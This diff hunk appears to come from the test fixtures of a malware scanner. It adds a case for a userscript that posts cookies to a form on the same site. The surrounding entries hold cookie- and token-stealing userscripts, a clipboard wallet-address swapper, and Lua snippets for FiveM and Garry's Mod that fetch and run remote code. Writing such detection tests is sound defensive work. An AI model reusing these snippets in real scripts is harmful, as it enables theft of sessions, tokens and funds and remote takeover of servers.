@@ -29,6 +29,7 @@ FOUND = {
     'userscript, cookies': ('a.user.js', USER % ('*://*/*', 'GM_xmlhttpRequest({method:"POST",url:"' + SITE + '/c",data:document.coo~~kie});'), T.COOKIE),
     'userscript, cookies by name': ('a.user.js', USER % ('*://*/*', 'const c=document.coo~~kie;\nfetch("' + SITE + '/c",{method:"POST",body:c});'), T.COOKIE),
     'sign-in to a chat': ('a.user.js', USER % ('https://discord.com/*', 'fetch("' + CHAT + '",{method:"POST",body:JSON.stringify({content:localStorage.to~~ken})});'), T.TOKEN),
+    'cookies to a form on the same site': ('a.user.js', USER % ('https://docs.example.org/*', 'fetch("https://docs.example.org/u/0/forms/d/1/answer",{method:"POST",body:document.coo~~kie});'), T.COOKIE),
     'swaps in the copied text': ('a.user.js', USER % ('*://*/*', 'document.addEventListener("copy",e=>{e.clipboardData.setData("text/plain",getSelection().toString().replace(/0x[a-fA-F0-9]{40}/,"0x' + '1' * 40 + '"))});'), T.SWAPS),
     'FiveM': ('server.lua', 'PerformHttp~~Request("' + SITE + '/x", function(err, text, h)\n  assert(lo~~ad(text))()\nend)', G.SERVER),
     'Garry\'s Mod': ('a.lua', 'http.Fetch("' + SITE + '/x", function(b) Run~~String(b) end)', G.SERVER),
